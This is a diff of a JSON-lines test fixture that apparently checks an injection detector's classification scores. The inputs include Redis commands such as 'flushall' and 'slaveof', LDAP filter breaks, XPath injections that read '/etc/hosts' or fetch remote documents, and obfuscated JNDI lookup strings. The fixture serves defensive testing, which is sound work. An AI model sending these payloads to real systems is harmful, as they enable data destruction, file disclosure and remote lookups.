+{"param":"q","value":"slaveof 10.0.0.1 6379","origin":"vector","expect":{"class":"nosqli","score":3,"families":["redis"]},"scores":{"nosqli":[3,["nosqli.redis"]]}},
+{"param":"q","value":"flushall","origin":"vector","expect":{"class":"nosqli","score":3,"families":["redis"]},"scores":{"nosqli":[3,["nosqli.redis"]]}},
+{"param":"q","value":"*(|(mail=*))","origin":"vector","expect":{"class":"ldapi","score":8,"families":["ldap_break","ldap_filter","ldap_wild","ldap_wild_close"]},"scores":{"ldapi":[8,["ldapi.ldap_filter","ldapi.ldap_wild_close","ldapi.ldap_composite","ldapi.ldap_attr_wild"]]}},
+{"param":"q","value":"*)(uid=*))(|(uid=*","origin":"vector","expect":{"class":"ldapi","score":11,"families":["ldap_break","ldap_filter","ldap_wild","ldap_wild_close"]},"scores":{"ldapi":[11,["ldapi.ldap_break","ldapi.ldap_filter","ldapi.ldap_wild_close","ldapi.ldap_composite","ldapi.ldap_attr_wild"]]}},
 {"param":"q","value":"' or count(/*)=1 or '","origin":"vector","expect":{"class":"xpathi","score":5,"families":["boolean","xpath_count"]},"scores":{"sqli":[2,["sqli.quote_break"]],"xpathi":[5,["xpathi.xpath_count","xpathi.xpath_break"]]}},
-{"param":"user","value":"x' or name()='a","origin":"vector","expect":{"class":"xpathi","score":3,"families":["boolean"]},"scores":{"sqli":[2,["sqli.quote_break"]],"xpathi":[3,["xpathi.xpath_break"]]}},
-{"param":"q","value":"' and string-length(//user[1]/pass)>3 or '","origin":"vector","expect":{"class":"xpathi","score":5,"families":["boolean","xpath_func"]},"scores":{"sqli":[2,["sqli.quote_break"]],"xpathi":[5,["xpathi.xpath_func","xpathi.xpath_break"]]}},
+{"param":"user","value":"x' or name()='a","origin":"vector","expect":{"class":"xpathi","score":6,"families":["boolean"]},"scores":{"sqli":[2,["sqli.quote_break"]],"xpathi":[6,["xpathi.xpath_break","xpathi.xpath_node_cmp"]]}},
+{"param":"q","value":"' and string-length(//user[1]/pass)>3 or '","origin":"vector","expect":{"class":"xpathi","score":7,"families":["boolean","xpath_func","xpath_path"]},"scores":{"sqli":[2,["sqli.quote_break"]],"xpathi":[7,["xpathi.xpath_func","xpathi.xpath_break","xpathi.xpath_path"]]}},
+{"param":"q","value":"x' or name()='username' or 'x'='y","origin":"vector","expect":{"class":"xpathi","score":6,"families":["boolean"]},"scores":{"sqli":[5,["sqli.cmp_str","sqli.quote_break"]],"xpathi":[6,["xpathi.xpath_break","xpathi.xpath_node_cmp"]]}},
+{"param":"q","value":"' or name()='user","origin":"vector","expect":{"class":"xpathi","score":6,"families":["boolean"]},"scores":{"sqli":[2,["sqli.quote_break"]],"xpathi":[6,["xpathi.xpath_break","xpathi.xpath_node_cmp"]]}},
+{"param":"q","value":"x' or position()=1 or 'a'='b","origin":"vector","expect":{"class":"xpathi","score":6,"families":["boolean"]},"scores":{"sqli":[5,["sqli.cmp_str","sqli.quote_break"]],"xpathi":[6,["xpathi.xpath_break","xpathi.xpath_node_cmp"]]}},
+{"param":"q","value":"doc('http://x.test/a.xml')","origin":"vector","expect":{"class":"xpathi","score":3,"families":["xpath_func"]},"scores":{"xpathi":[3,["xpathi.xpath_doc"]]}},
+{"param":"q","value":"unparsed-text('/etc/hosts')","origin":"vector","expect":{"class":"cmdi","score":3,"families":["path"]},"scores":{"cmdi":[3,["cmdi.files"]],"traversal":[3,["traversal.sensitive_file"]],"xpathi":[3,["xpathi.xpath_doc"]]}},
+{"param":"q","value":"DOC('HTTP://X.TEST/A.XML')","origin":"vector","expect":{"class":"xpathi","score":3,"families":["xpath_func"]},"scores":{"xpathi":[3,["xpathi.xpath_doc"]]}},
+{"param":"q","value":"UNPARSED-TEXT('/ETC/HOSTS')","origin":"vector","expect":{"class":"cmdi","score":3,"families":["path"]},"scores":{"cmdi":[3,["cmdi.files"]],"traversal":[3,["traversal.sensitive_file"]],"xpathi":[3,["xpathi.xpath_doc"]]}},
+{"param":"q","value":"' or //user[1]","origin":"vector","expect":null,"scores":{"sqli":[2,["sqli.quote_break"]],"xpathi":[2,["xpathi.xpath_path"]]}},
+{"param":"q","value":"x/text()","origin":"vector","expect":null,"scores":{"xpathi":[2,["xpathi.xpath_path"]]}},
+{"param":"q","value":"']|//*","origin":"vector","expect":null,"scores":{"xpathi":[2,["xpathi.xpath_union_break"]]}},
+{"param":"q","value":"a |//*| b","origin":"vector","expect":null,"scores":{"xpathi":[2,["xpathi.xpath_union_break"]]}},
+{"param":"q","value":"A |//*| B","origin":"vector","expect":null,"scores":{"xpathi":[2,["xpathi.xpath_union_break"]]}},
 {"param":"q","value":"${${lower:j}ndi:x}","origin":"vector","expect":{"class":"jndi","score":3,"families":["nested"]},"scores":{"ssti":[1,["ssti.tpl_delims"]],"jndi":[3,["jndi.nested"]]}},
 {"param":"q","value":"${${env:NaN:-j}ndi${env:NaN:-:}}","origin":"vector","expect":{"class":"jndi","score":3,"families":["nested"]},"scores":{"ssti":[1,["ssti.tpl_delims"]],"jndi":[3,["jndi.nested"]]}},
 {"param":"q","value":"${${::-j}${::-n}di:x}","origin":"vector","expect":{"class":"jndi","score":3,"families":["nested"]},"scores":{"ssti":[1,["ssti.tpl_delims"]],"jndi":[3,["jndi.nested"]]}},
